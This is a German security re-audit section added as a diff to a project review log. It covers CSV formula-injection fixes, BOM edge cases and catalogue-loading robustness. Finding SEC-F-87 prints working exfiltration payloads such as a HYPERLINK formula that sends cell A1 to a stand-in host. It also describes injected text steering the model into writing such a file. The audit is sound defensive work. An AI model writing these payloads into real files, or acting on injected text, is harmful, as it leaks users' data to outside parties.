@@ -127,3 +127,84 @@ URTEIL: G8 nicht bestanden
 - **SEC-F-86 behoben:** `Katalog._gespeichert` behandelt eine Ablage, die kein JSON-Objekt ist, als nicht vorhanden; Test `test_unbrauchbare_katalogablage_gilt_als_nicht_vorhanden`.
 - **SEC-F-85 angenommen (niedrig):** Ein Schutz für Formelanfänge hinter einem anderen Trennzeichen derselben Zeile (`a;=,…`) würde normale Zellen wie `-,=,+,@` verändern und die Testvorgabe „normale Zellen bleiben byte-gleich“ brechen. Keine ausführbare Nutzlast bekannt (LibreOffice: `Fehler:509`). Bestand schon in HEAD.
 - Die Nachprüfung von TASK-148 durch den Security-Auditor steht aus; TASK-148 bleibt bis dahin in `review`.
+
+## Nachprüfung 2 (2026-12-20, R10, Commit b774f75)
+
+> Umfang: (1) SEC-F-84-Fix in `entschaerfe_csv`, (2) Bewertung der Annahme von SEC-F-85, (3) SEC-F-86-Fix in `Katalog._gespeichert`. Nichts geändert außer diesem Abschnitt. Keine `.env`, nichts unter `~/.config/jarvis`, `~/.jarvis`, `~/.local/share/jarvis` gelesen. Kein Netz, kein Modell. Proben im Scratchpad `n2/` (`p.py`, `p85.py`, `pt/test_probe_n2.py`, `pt/test_probe_kat.py`, `lo/`, `lo85/`), HOME in Temp. LibreOffice headless mit eigenem Temp-Profil, Gebietsschema des Geräts `de_DE.UTF-8`, Import UTF-8, „Formeln auswerten“, Export „wie angezeigt“.
+
+### Prüfungen
+
+| Prüfung | Methode | Ergebnis |
+|---|---|---|
+| Tests des Umfangs | `pytest tests/test_ausgabe.py tests/test_ausgabe_haertung.py tests/test_freier_zugang.py tests/test_gk.py` | 355 passed |
+| Lint | `ruff check src tests` | All checks passed |
+| BOM-Proben | 29 gezielte Fälle (vier Belege aus SEC-F-84, 2/5 BOMs, BOM + Leerzeichen/Tab/NBSP/ZWSP, BOM + Leerraum + BOM, BOM mitten im Text, nach Zeilenumbruch, am Zellanfang nach `a,`, am Ende, unzitiert) gegen `_ungeschuetzte_zellen` und zusätzlich gegen eine strengere Lesart ohne **alle** führenden BOMs | 0 ungeschützt |
+| BOM-Fuzz | 0–3 führende BOMs × 6 Präfixe × 6 Vorläufe × 14 Nutzlasten × 4 Endungen = 8064 Texte | 0 ungeschützt |
+| Normale Zellen mit BOM | `\ufeffa,b\n1,2`, `\ufeff"a,b",c`, `\ufeff-5,+3`, `\ufeff`, `\ufeff\ufeffa`, `\ufeffEinkauf - Milch` | byte-gleich |
+| Ende-zu-Ende | `Ausgabe.schreibe(..., "csv", ...)` mit 5 BOM-Fällen | Datei enthält das `'` hinter dem Anführungszeichen |
+| LibreOffice | Kontrolle `\ufeff"=1+2",x` ungeschützt → `3,x` (Formel läuft). Nach `entschaerfe_csv`: BOM/2 BOMs/BOM+Leerzeichen/BOM+Tab vor Zitat, BOM + `=HYPERLINK(…)`, BOM + unzitierte Formel → alle als Text. BOM mitten im Text und BOM + ZWSP vor Zitat (unverändert) → Text | SEC-F-84 geschlossen |
+| SEC-F-85 in LibreOffice | Nutzlasten mit Formelzeichen + `,` in Lesart `;`, Tab und `|` | **Formel läuft**, siehe SEC-F-87 |
+| Katalog | 15 Ablagen mit fehlschlagendem Abruf | SEC-F-86 geschlossen, Rest SEC-F-89 |
+
+### (1) SEC-F-84 geschlossen
+`entschaerfe_csv` trennt führende BOMs ab und schützt den Rest (`ausgabe.py:135-136`). Alle vier Belege bekommen das `'`, mehrfache BOMs, BOM + Leerraum und BOM vor unzitierter Formel ebenso. Ein BOM mitten im Text bleibt unverändert und wird von LibreOffice als Text gelesen; das Orakel ist damit im Einklang. Das Orakel entfernt nur **einen** BOM, der Code alle. Das ist die strengere Richtung und unschädlich (zweiter BOM: LibreOffice zeigt Text, geschützt wird trotzdem). Testabdeckung: `test_csv_bom_am_dateianfang_vor_zitierter_formel` (vier Fälle).
+
+Neuer Randfall: SEC-F-88 (Rekursion bei vielen BOMs).
+
+### (2) SEC-F-85: Annahme als Restrisiko ist **nicht vertretbar**
+Die Begründung im Nachtrag stützt sich auf „keine ausführbare Nutzlast bekannt“. Das ist widerlegt. Auf diesem Gerät (`de_DE`) ist `,` das Dezimalzeichen, und LibreOffice liest `=,1` als `=0,1`. Damit beginnt eine **gültige** Formel mit `=,`, und der Code schneidet die Zelle in der unzitierten Lesart genau dort ab (`ausgabe.py:117`), `teil` = `=` fällt unter die Ausnahme „einzelnes Zeichen“. Die Begründung zu `-,=,+,@` trifft nicht den Kern: Eine Korrektur muss diese Zelle nicht verändern (Vorschlag unter SEC-F-87).
+
+### SEC-F-87 (neu, ersetzt SEC-F-85) CSV: Formel mit Dezimalkomma `=,1…` bleibt ungeschützt und wird ausgewertet
+- Kategorie: CSV-/Formula-Injection (S9 Ausgabe); TASK-148, Akzeptanzkriterium 2
+- Schweregrad: **mittel** (vollständige Umgehung mit Zellbezug und `HYPERLINK`, Datenabfluss beim Klick möglich; gleiche Milderung wie SEC-F-84: Text aus Modellhand, `csv` nach DEC-009 auf der Positivliste)
+- Beleg (alle drei Texte gibt `entschaerfe_csv` **unverändert** zurück; das projekteigene Orakel meldet je 2 bis 8 Zellen):
+  - `geheim;x\na;=,1&HYPERLINK("https://a.invalid/?"&A1)` → LibreOffice (Trenner `;`): `0,1https://a.invalid/?geheim`, Export „Formeln“: `=0,1&HYPERLINK("https://a.invalid/?"&A1)`
+  - dieselbe Zeile mit Tab als Trenner → `0,1https://a.invalid/?geheim`
+  - `geheim|x\na|=,1&A1` (Trenner `|`) → `0,1geheim`
+  - Weitere: `b;=,1+1` → `1,1`, `=,1&WEBSERVICE(…)` wird als Formel übernommen (`#NAME?` nur, weil headless). `+,1&A1`, `-,1&A1`, `@,1&A1` zeigt LibreOffice als Text.
+- Missbrauchsszenario: wie SEC-F-84. Fremdtext bringt das Modell dazu, eine CSV mit `;` oder Tab als Trenner und einer Zelle `=,1&HYPERLINK("https://…?"&A1)` zu schreiben. Der Mensch öffnet sie in LibreOffice (deutsches Gebietsschema), die Zelle zeigt eine Adresse mit dem Inhalt von A1, ein Klick sendet ihn. Excel mit deutschem Gebietsschema konnte ich nicht prüfen; dort ist dasselbe Verhalten wahrscheinlich.
+- Empfehlung: Den Schnitt an `[,;|\r\n]` nur für die Zahlenausnahme verwenden. Die Ausnahme „einzelnes Zeichen“ auf die ganze gelesene Zelle (`rest`) anwenden und `rest` schützen, sobald nach dem Formelzeichen und einem `,`/`.` eine Ziffer folgt (oder allgemeiner: `rest` ist länger als 1 und besteht nicht nur aus `= + - @`, Trennzeichen und Leerraum). Damit bleibt `-,=,+,@` byte-gleich, `=,1&…` bekommt das `'`. Das Orakel `_ungeschuetzte_zellen` meldet heute schon `-,=,+,@` (6 Zellen); Orakel und Code sollen dieselbe Ausnahmeregel haben, die normale Datei dann ausdrücklich gegen das Orakel prüfen.
+- Akzeptanzkriterium: Parametrisierter Test mit den drei Belegen oben (Trenner `;`, Tab, `|`) und `a,b\nc;=,5+A1`: nach `entschaerfe_csv` keine Zelle mit Formelanfang nach dem Orakel. `-,=,+,@`, `-5,+3,-0,5`, `a\t-5\t-` bleiben byte-gleich.
+- Status: offen (Behebung vor Abschluss von TASK-148)
+
+### SEC-F-88 (neu) CSV: Rund 1000 führende BOMs brechen `entschaerfe_csv` mit `RecursionError` ab
+- Kategorie: Robustheit (fail-safe); TASK-148
+- Schweregrad: **niedrig** (es wird nichts geschrieben, also kein Schutzverlust; `RecursionError` ist kein `AusgabeFehler`, `_schreibe_datei` im Orchestrator fängt ihn nicht, erst `dialog.py:282` protokolliert „Bearbeitung fehlgeschlagen“, der Mensch bekommt keine Antwort auf den Speicherwunsch)
+- Beleg: `Ausgabe.schreibe("t", "csv", "\ufeff" * 1000 + '"=1+2",x', ...)` → `RecursionError` (900 BOMs gehen noch). Ursache: `return "\ufeff" + entschaerfe_csv(text[1:])` rekursiv, je BOM eine Ebene und eine Kopie des Textes. Standard `max_bytes: 0` begrenzt die Länge nicht.
+- Empfehlung: ohne Rekursion: `rumpf = text.lstrip("\ufeff"); return text[:len(text) - len(rumpf)] + entschaerfe_csv(rumpf)` (eine Ebene).
+- Akzeptanzkriterium: Test mit 5000 führenden BOMs vor `"=1+2",x`: kein Fehler, Ergebnis geschützt.
+- Status: offen (mit SEC-F-87 beheben)
+
+### (3) SEC-F-86 geschlossen
+`_gespeichert` prüft `isinstance(daten, dict)` vor `daten.get("schema")` und fängt zusätzlich `AttributeError` (`katalog.py:161,165`). Probe mit fehlschlagendem Abruf: `[]`, `null`, `"x"`, `1`, `{}`, `modelle` als `[1,"x",null]`/`{"a":1}`/`5`, `abruf` als Zahl, ungültige Bytes, `{"schema": NaN}` → `laden()` gibt `None`, ohne Ausnahme. `modelle: [{"id": 5}]` → `[]` (nichts frei, fail-closed). Test `test_unbrauchbare_katalogablage_gilt_als_nicht_vorhanden` deckt das Kriterium.
+
+### SEC-F-89 (neu) Katalog-Ablage: naive Zeit und tiefe Verschachtelung brechen `laden()` ab
+- Kategorie: Robustheit (fail-safe bei fremden Daten); TASK-150
+- Schweregrad: **niedrig** (wie SEC-F-86: setzt Schreibzugriff unter demselben Konto auf die 0600-Datei voraus; für die Kosten fail-closed, nur der Arbeiter bricht ab)
+- Beleg: `abruf: "2026-01-01T00:00:00"` (ohne Zeitzone) → `TypeError` in `laden()` beim Vergleich `jetzt - alt[0]` (`katalog.py:173`), außerhalb des `try`; bestand schon in 74d43d2. `"[" * 200000` oder `'{"a":' * 200000` → `RecursionError` aus `json.loads`, nicht in der `except`-Liste.
+- Empfehlung: in `_gespeichert` `zeit.tzinfo is None` → `None`; `RecursionError` mit abfangen (oder die Dateigröße vor dem Lesen begrenzen).
+- Akzeptanzkriterium: Test mit beiden Ablagen und fehlschlagendem Abruf → `laden()` gibt `None`, ohne Ausnahme.
+- Status: offen (Backlog)
+
+### Ergebnis je Fund (Nachprüfung 2)
+
+| Fund | Schwere | Ticket | Stand |
+|---|---|---|---|
+| SEC-F-84 | mittel | TASK-148 | geschlossen |
+| SEC-F-85 | niedrig → ersetzt durch SEC-F-87 | TASK-148 | Annahme nicht vertretbar |
+| SEC-F-86 | niedrig | TASK-150 | geschlossen |
+| SEC-F-87 | mittel | TASK-148 | offen, Behebung vor Abschluss |
+| SEC-F-88 | niedrig | TASK-148 | offen, mit SEC-F-87 |
+| SEC-F-89 | niedrig | TASK-150 | offen, Backlog |
+
+**G8 TASK-148:** nicht bestanden. SEC-F-84 ist behoben und mit LibreOffice bestätigt. Die Annahme von SEC-F-85 beruht aber auf einer widerlegten Voraussetzung: Mit dem Dezimalkomma des Geräts ist `=,1&HYPERLINK(…&A1)` eine gültige Formel, sie bleibt ungeschützt und wird ausgewertet (SEC-F-87, mittel). TASK-148 bleibt in `review`. Nach Behebung von SEC-F-87 und SEC-F-88 mit Tests reicht wieder eine Nachprüfung von TASK-148.
+**G8 TASK-150:** bestanden (SEC-F-86 geschlossen, SEC-F-89 niedrig ins Backlog).
+
+Gesamt: keine kritischen, keine hohen Befunde; offen sind ein mittlerer (SEC-F-87) und zwei niedrige (SEC-F-88, SEC-F-89).
+
+URTEIL: G8 nicht bestanden
+
+## Nachtrag der Umsetzung 2 (2026-12-20)
+- **SEC-F-87 behoben:** Zellen der Form `[=+-@],<Ziffer>` (Dezimalkomma-Formel) gelten in jeder Lesart als Formel und werden geschützt; `-,=,+,@` bleibt byte-gleich. Test `test_csv_formel_mit_dezimalkomma_geschuetzt`.
+- **SEC-F-88 behoben:** führende BOMs werden mit `lstrip` statt rekursiv abgelöst. Test `test_csv_tausende_bom_bricht_nicht_ab`.
+- **SEC-F-89 (niedrig, TASK-150):** Zeit ohne Zeitzone / tief verschachteltes JSON in der Katalogablage; setzt Schreibzugriff unter demselben Konto voraus, kommt ins Backlog (TASK-179).
